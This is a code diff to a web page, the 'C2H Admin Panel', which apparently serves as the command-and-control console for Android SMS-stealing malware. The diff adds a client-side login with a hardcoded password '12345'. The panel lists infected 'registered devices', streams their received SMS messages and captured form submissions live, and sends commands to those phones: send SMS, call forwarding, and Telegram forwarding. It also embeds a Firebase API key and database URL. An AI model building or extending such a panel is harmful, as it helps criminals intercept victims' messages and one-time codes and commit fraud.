@@ -25,6 +25,90 @@
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
         body { background-color: var(--bg-dark); color: var(--text-primary); display: flex; flex-direction: column; height: 100vh; overflow: hidden; }
 
+        /* --- LOGIN PAGE STYLES --- */
+        .login-container {
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            padding: 20px;
+        }
+        .login-card {
+            background: var(--card-dark);
+            border-radius: 20px;
+            padding: 40px 30px;
+            width: 100%;
+            max-width: 350px;
+            text-align: center;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.5);
+            border: 1px solid rgba(52, 152, 219, 0.3);
+        }
+        .channel-logo {
+            width: 100px;
+            height: 100px;
+            border-radius: 50%;
+            object-fit: cover;
+            margin-bottom: 20px;
+            border: 3px solid var(--accent-blue);
+            box-shadow: 0 0 20px rgba(52,152,219,0.5);
+        }
+        .login-title {
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 25px;
+            background: var(--button-gradient);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .login-input {
+            width: 100%;
+            background: var(--primary-dark);
+            border: 1px solid var(--text-secondary);
+            color: var(--text-primary);
+            padding: 14px 18px;
+            border-radius: 10px;
+            font-size: 16px;
+            margin-bottom: 20px;
+            text-align: center;
+            letter-spacing: 2px;
+        }
+        .login-input:focus {
+            outline: none;
+            border-color: var(--accent-blue);
+        }
+        .login-btn {
+            background: var(--button-gradient);
+            color: white;
+            border: none;
+            padding: 14px;
+            border-radius: 10px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            transition: transform 0.2s;
+        }
+        .login-btn:active { transform: scale(0.98); }
+        .forgot-password {
+            display: block;
+            margin-top: 20px;
+            color: var(--text-secondary);
+            text-decoration: none;
+            font-size: 14px;
+            cursor: pointer;
+            transition: color 0.2s;
+        }
+        .forgot-password:hover { color: var(--accent-blue); }
+        .error-msg {
+            color: var(--offline-status);
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+        }
+
         /* --- HEADERS --- */
         .header { background-color: var(--primary-dark); padding: 15px 20px; text-align: center; box-shadow: 0 2px 10px rgba(0,0,0,0.5); position: relative; z-index: 10; display: flex; justify-content: center; align-items: center; }
         .header h1 { font-size: 20px; font-weight: bold; margin: 0; }
@@ -84,49 +168,66 @@
 </head>
 <body>
 
-    <!-- VIEW 1: MAIN DASHBOARD -->
-    <div id="view-dashboard" class="view active">
-        <div class="header"><h1>C2H Admin Panel</h1></div>
-        <div class="content-area">
-            <div class="main-buttons">
-                <button class="btn" onclick="openModal('modal-forwarding')">UPDATE FORWARDING</button>
-                <button class="btn" onclick="openModal('modal-telegram')">UPDATE TELEGRAM</button>
-            </div>
-            <h3 style="margin-bottom: 10px; font-size: 16px;">Registered Devices</h3>
-            <div id="device-list"></div>
+    <!-- ========== LOGIN PAGE ========== -->
+    <div id="login-page" class="login-container">
+        <div class="login-card">
+            <img src="https://i.ibb.co/1tjQn5cf/38b284797bc8.jpg" alt="Channel Logo" class="channel-logo">
+            <div class="login-title">C2H ADMIN</div>
+            <input type="password" id="login-password" class="login-input" placeholder="Enter Password" autocomplete="off">
+            <button class="login-btn" onclick="checkLogin()">LOGIN</button>
+            <a class="forgot-password" onclick="showForgotMessage()">Forget Password?</a>
+            <div id="login-error" class="error-msg">Invalid Password! Try Again.</div>
         </div>
     </div>
 
-    <!-- VIEW 2: DEVICE CONTROL -->
-    <div id="view-device-control" class="view">
-        <div class="header">
-            <button class="back-btn" onclick="switchView('view-dashboard')">❮</button>
-            <div>
-                <h1>Device Control</h1>
-                <div style="font-size: 12px; color: var(--text-secondary); margin-top: 3px;">
-                    <span id="control-status-dot" class="status-dot offline"></span>
-                    Controlling: <span id="control-device-name">Loading...</span>
+    <!-- ========== MAIN PANEL (HIDDEN BY DEFAULT) ========== -->
+    <div id="panel-container" style="display: none; flex-direction: column; height: 100vh;">
+
+        <!-- VIEW 1: MAIN DASHBOARD -->
+        <div id="view-dashboard" class="view active">
+            <div class="header"><h1>C2H Admin Panel</h1></div>
+            <div class="content-area">
+                <div class="main-buttons">
+                    <button class="btn" onclick="openModal('modal-forwarding')">UPDATE FORWARDING</button>
+                    <button class="btn" onclick="openModal('modal-telegram')">UPDATE TELEGRAM</button>
+                </div>
+                <h3 style="margin-bottom: 10px; font-size: 16px;">Registered Devices</h3>
+                <div id="device-list"></div>
+            </div>
+        </div>
+
+        <!-- VIEW 2: DEVICE CONTROL -->
+        <div id="view-device-control" class="view">
+            <div class="header">
+                <button class="back-btn" onclick="switchView('view-dashboard')">❮</button>
+                <div>
+                    <h1>Device Control</h1>
+                    <div style="font-size: 12px; color: var(--text-secondary); margin-top: 3px;">
+                        <span id="control-status-dot" class="status-dot offline"></span>
+                        Controlling: <span id="control-device-name">Loading...</span>
+                    </div>
                 </div>
             </div>
-        </div>
-        <div class="content-area" style="display: flex; flex-direction: column;">
-            <div class="grid-2x2">
-                <button class="btn" onclick="switchView('view-forms')">GET FORMS</button>
-                <button class="btn" onclick="openModal('modal-send-sms')">SEND SMS</button>
-                <button class="btn full-width" onclick="openModal('modal-call-forward')">CALL FORWARDING</button>
+            <div class="content-area" style="display: flex; flex-direction: column;">
+                <div class="grid-2x2">
+                    <button class="btn" onclick="switchView('view-forms')">GET FORMS</button>
+                    <button class="btn" onclick="openModal('modal-send-sms')">SEND SMS</button>
+                    <button class="btn full-width" onclick="openModal('modal-call-forward')">CALL FORWARDING</button>
+                </div>
+                <h3 style="margin: 15px 0 10px 0; font-size: 16px;">Received SMS <span style="font-size:10px; color:var(--online-status);">(Live 🟢)</span></h3>
+                <div id="sms-list" style="flex: 1; overflow-y: auto; padding-bottom: 20px;"></div>
             </div>
-            <h3 style="margin: 15px 0 10px 0; font-size: 16px;">Received SMS <span style="font-size:10px; color:var(--online-status);">(Live 🟢)</span></h3>
-            <div id="sms-list" style="flex: 1; overflow-y: auto; padding-bottom: 20px;"></div>
         </div>
-    </div>
 
-    <!-- VIEW 3: FORM SUBMISSIONS -->
-    <div id="view-forms" class="view">
-        <div class="header">
-            <button class="back-btn" onclick="switchView('view-device-control')">❮</button>
-            <h1>Form Data List <span style="font-size:12px; color:var(--online-status);">(Live 🟢)</span></h1>
+        <!-- VIEW 3: FORM SUBMISSIONS -->
+        <div id="view-forms" class="view">
+            <div class="header">
+                <button class="back-btn" onclick="switchView('view-device-control')">❮</button>
+                <h1>Form Data List <span style="font-size:12px; color:var(--online-status);">(Live 🟢)</span></h1>
+            </div>
+            <div class="content-area" id="form-list"></div>
         </div>
-        <div class="content-area" id="form-list"></div>
+
     </div>
 
     <!-- MODALS -->
@@ -202,9 +303,9 @@
         </div>
     </div>
 
-    <!-- JAVASCRIPT LOGIC FOR REALTIME DATABASE -->
+    <!-- JAVASCRIPT LOGIC -->
     <script>
-        // 🔥 FIREBASE INIT (Realtime Database)
+        // 🔥 FIREBASE INIT (Realtime Database) - BILKUL SAME HAI
         const firebaseConfig = {
             apiKey: "AIzaSyA41nx2wZhT3ktQhL9EfPJypAjpfQ4DPkY",
             databaseURL: "https://c2htest3-default-rtdb.firebaseio.com",
@@ -216,10 +317,67 @@
 
         let currentDeviceId = null;
         let devicesData = {};
-        let deleteAction = null; 
+        let deleteAction = null;
+
+        // ========== LOGIN FUNCTIONS ==========
+        function checkLogin() {
+            const password = document.getElementById('login-password').value;
+            const errorDiv = document.getElementById('login-error');
+            
+            if (password === "12345") {
+                // Successful login - hide login page and show panel
+                document.getElementById('login-page').style.display = 'none';
+                document.getElementById('panel-container').style.display = 'flex';
+                errorDiv.style.display = 'none';
+                // Initialize panel data after login
+                initializePanel();
+            } else {
+                errorDiv.style.display = 'block';
+                document.getElementById('login-password').value = '';
+                document.getElementById('login-password').focus();
+            }
+        }
+
+        function showForgotMessage() {
+            alert("Beta Tere Bass Ki Baat Nhi Baap Se Password Puch");
+        }
+
+        // Enter key se bhi login ho
+        document.getElementById('login-password').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                checkLogin();
+            }
+        });
+
+        // ========== PANEL FUNCTIONS (SAME AS BEFORE) ==========
+        function initializePanel() {
+            // Load config and devices after panel is shown
+            loadConfig();
+            loadDevices();
+        }
+
+        function loadConfig() {
+            db.ref('config').on('value', snapshot => {
+                const data = snapshot.val();
+                if(data) {
+                    if(data.sms_forward) document.getElementById('inp-fwd-num').value = data.sms_forward.forward_number || '';
+                    if(data.telegram) {
+                        document.getElementById('inp-bot-token').value = data.telegram.telegram_bot_token || '';
+                        document.getElementById('inp-chat-id').value = data.telegram.telegram_chat_id || '';
+                    }
+                }
+            });
+        }
+
+        function loadDevices() {
+            db.ref('devices').on('value', snapshot => {
+                devicesData = snapshot.val() || {};
+                renderDevices();
+            });
+        }
 
         function switchView(viewId) {
-            document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
+            document.querySelectorAll('#panel-container .view').forEach(v => v.classList.remove('active'));
             document.getElementById(viewId).classList.add('active');
         }
 
@@ -249,18 +407,6 @@
             return ((new Date() - lastSeenDate) / 60000) < 3; 
         }
 
-        // 1. LOAD CONFIG
-        db.ref('config').on('value', snapshot => {
-            const data = snapshot.val();
-            if(data) {
-                if(data.sms_forward) document.getElementById('inp-fwd-num').value = data.sms_forward.forward_number || '';
-                if(data.telegram) {
-                    document.getElementById('inp-bot-token').value = data.telegram.telegram_bot_token || '';
-                    document.getElementById('inp-chat-id').value = data.telegram.telegram_chat_id || '';
-                }
-            }
-        });
-
         function saveConfig(type) {
             if(type === 'forwarding') {
                 db.ref('config/sms_forward').set({ forward_number: document.getElementById('inp-fwd-num').value });
@@ -276,14 +422,9 @@
             }
         }
 
-        // 2. LOAD DEVICES
-        db.ref('devices').on('value', snapshot => {
-            devicesData = snapshot.val() || {};
-            renderDevices();
-        });
-
         function renderDevices() {
             const list = document.getElementById('device-list');
+            if(!list) return;
             list.innerHTML = '';
             
             Object.keys(devicesData).forEach(id => {
@@ -317,7 +458,6 @@
             db.ref('commands/' + id).remove();
         }
 
-        // 3. SELECT DEVICE & LOAD DATA (Live Updates)
         function selectDevice(id, dev) {
             currentDeviceId = id;
             document.getElementById('control-device-name').innerText = `${dev.brand} ${dev.model}`;
@@ -332,11 +472,8 @@
             smsList.innerHTML = '';
             formList.innerHTML = '';
 
-            // Turn off previous listeners
-            db.ref('devices').off('child_added');
-            db.ref('devices').off('child_removed');
-
             // 🔥 LIVE SMS LISTENER
+            db.ref(`devices/${id}/received_sms`).off();
             db.ref(`devices/${id}/received_sms`).on('child_added', snapshot => {
                 const sms = snapshot.val();
                 const div = document.createElement('div');
@@ -359,6 +496,7 @@
             });
 
             // 🔥 LIVE FORM LISTENER
+            db.ref(`devices/${id}/form_submissions`).off();
             db.ref(`devices/${id}/form_submissions`).on('child_added', snapshot => {
                 const form = snapshot.val();
                 const div = document.createElement('div');
@@ -386,7 +524,6 @@
             }
         }
 
-        // 4. SEND COMMANDS
         function sendCommand(type, action = null) {
             if(!currentDeviceId) return;
 
@@ -414,17 +551,21 @@
             }).then(() => showSuccess("Command sent successfully!"));
         }
 
-        // 5. LIVE AUTO-REFRESH (Every 2 seconds for Online Status)
+        // Auto refresh online status
         setInterval(() => {
-            if(document.getElementById('view-dashboard').classList.contains('active')) {
-                renderDevices();
-            }
-            if(currentDeviceId && devicesData[currentDeviceId]) {
-                const online = isOnline(devicesData[currentDeviceId].last_seen);
-                document.getElementById('control-status-dot').className = `status-dot ${online ? 'online' : 'offline'}`;
+            if(document.getElementById('panel-container').style.display === 'flex') {
+                if(document.getElementById('view-dashboard').classList.contains('active')) {
+                    renderDevices();
+                }
+                if(currentDeviceId && devicesData[currentDeviceId]) {
+                    const online = isOnline(devicesData[currentDeviceId].last_seen);
+                    const statusDot = document.getElementById('control-status-dot');
+                    if(statusDot) {
+                        statusDot.className = `status-dot ${online ? 'online' : 'offline'}`;
+                    }
+                }
             }
         }, 2000);
-
     </script>
 </body>
 </html>
